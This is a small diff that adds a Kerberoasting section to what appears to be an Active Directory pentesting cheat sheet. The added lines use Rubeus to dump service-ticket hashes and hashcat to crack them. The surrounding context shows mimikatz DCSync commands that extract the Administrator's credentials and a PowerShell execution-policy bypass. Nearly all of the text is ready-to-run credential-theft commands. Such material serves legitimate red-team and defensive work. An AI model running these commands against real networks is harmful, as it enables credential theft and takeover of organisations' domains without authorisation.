@@ -274,6 +274,10 @@ powershell -ep bypass
 mimikatz # lsadump::dcsync /user:corp\Administrator
 mimikatz # lsadump::dcsync /user:corp\<username>
 
+/// Kerberoasting
+.\Rubeus.exe kerberoast /outfile:hashes.kerberoast
+[option] hashcat -m 13100 <hashfile> <Wordlists> -r <rule> --force
+
 ```
 
 check history 
